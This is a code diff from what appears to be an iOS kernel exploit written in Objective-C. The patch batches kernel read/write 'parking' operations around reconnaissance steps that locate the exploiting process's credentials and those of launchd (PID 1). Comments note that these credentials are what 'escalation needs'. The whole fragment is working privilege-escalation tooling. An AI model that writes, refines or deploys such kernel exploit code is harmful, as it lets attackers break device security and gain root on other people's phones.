@@ -1520,6 +1520,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     [self append:@"=== PHASE A: read-only recon ==="];
 
     // A1: Resolve OUR process
+    // v87: defer parking across the entire A1+A2 batch — one park at the end.
+    krw_defer_parking(1);
     uint64_t c = 0, t = 0, p = 0, thread = 0, tro = 0, credential = 0;
     BOOL resolved = [self chainResolveFull:getpid() c:&c t:&t p:&p
                                     thread:&thread tro:&tro
@@ -1540,6 +1542,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         (unsigned long long)myUcred);
     [self append:[NSString stringWithFormat:
         @"A2 proc=%#llx proc_ro=%#llx ucred=%#llx", p, myProcRo, myUcred]];
+    krw_defer_parking(0); // v87: end A1+A2 batch — single park
 
     // v75: bail only when ucred is missing — that's what escalation needs.
     // chainResolveFull may return NO for unrelated reasons (e.g. thread
@@ -1569,6 +1572,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     uint32_t kernelUID = UINT32_MAX;
 
     // A5: Resolve launchd (PID 1)
+    // v87: defer parking across the entire A5 batch — one park at the end.
+    krw_defer_parking(1);
     uint64_t lc = 0, lt = 0, lp = 0, lthread = 0, ltro = 0, lcred = 0;
     BOOL lResolved = [self chainResolveFull:1 c:&lc t:&lt p:&lp
                                      thread:&lthread tro:&ltro
@@ -1583,6 +1588,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     [self append:[NSString stringWithFormat:
         @"A5 launchd ok=%d proc=%#llx proc_ro=%#llx ucred=%#llx",
         lResolved, lp, launchdProcRo, launchdUcred]];
+    krw_defer_parking(0); // v87: end A5 batch — single park
 
     // v85: A5b launchd ucred dump SKIPPED — costs 6 windows + 1 park = 7 F2-B ops.
     // A5 already resolved launchdProcRo and launchdUcred which is all B2/B3 need.
